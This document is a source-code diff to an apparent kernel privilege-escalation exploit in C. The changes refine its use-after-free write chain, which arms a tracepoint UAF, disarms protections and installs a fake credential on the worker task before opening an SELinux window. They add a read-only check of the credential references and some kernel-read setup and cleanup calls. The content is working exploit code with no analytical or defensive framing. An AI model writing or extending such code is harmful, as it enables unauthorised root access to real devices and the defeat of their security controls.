@@ -188,6 +188,7 @@ static int mode_write(void)
         ring_restore();
         return 1;
     }
+    (void)kfast_try_enable();
     wlog("[hist] write: arming ok_to_free_tracepoints with one UAF write\n");
     rc = hist_arm_oktf(g_slide);
     if (rc == 0) {
@@ -197,6 +198,7 @@ static int mode_write(void)
     } else {
         wlog("[!] write: UAF bootstrap failed\n");
     }
+    kread_cleanup();
     ring_restore();
     return rc ? 1 : 0;
 }
@@ -251,6 +253,7 @@ static int mode_run(void)
     }
     if (cve_prepare() != 0)
         goto out;
+    (void)kfast_try_enable();
     {
         /* One run per boot: the first write of a session clears this flag and
          * a previous write/run already consumed the clean boot state. */
@@ -268,17 +271,27 @@ static int mode_run(void)
     }
 
     wlog("[hist] cred=%#llx task=%#llx; starting UAF writes\n", cred, task);
-    if (hist_arm_oktf(g_slide) != 0) {
-        wlog("[!] arm failed; aborting\n");
-        goto out;
-    }
-    if (vr_disarm(task, g_slide) != 0) {
-        wlog("[!] vr disarm failed; aborting\n");
-        goto out;
-    }
-    if (patch_cred(cred) != 0) {
-        wlog("[!] cred patch failed; aborting\n");
-        goto out;
+    {
+        /* Read-only: fail before the first kernel write if the worker cred
+         * references cannot be copied into the fake cred. */
+        struct cred_refs cref;
+
+        if (read_cred_refs(cred, &cref) != 0) {
+            wlog("[!] cannot read worker cred references; not writing\n");
+            goto out;
+        }
+        if (hist_arm_oktf(g_slide) != 0) {
+            wlog("[!] arm failed; aborting\n");
+            goto out;
+        }
+        if (vr_disarm(task, g_slide) != 0) {
+            wlog("[!] vr disarm failed; aborting\n");
+            goto out;
+        }
+        if (install_fake_cred(task, &cref) != 0) {
+            wlog("[!] cred patch failed; aborting\n");
+            goto out;
+        }
     }
     if (selinux_window_store(g_slide) != 0) {
         wlog("[!] selinux window failed; aborting\n");
@@ -382,6 +395,7 @@ out:
         kill(child, SIGKILL);
         waitpid(child, NULL, 0);
     }
+    kread_cleanup();
     ksu_cleanup();
     ring_restore();
     return rc;
@@ -440,6 +454,7 @@ int main(int argc, char **argv)
         fprintf(stderr, "out of memory\n");
         return 1;
     }
+    cve_shared_init();
     if (!strcmp(mode, "probe")) {
         int rc = probe();
 
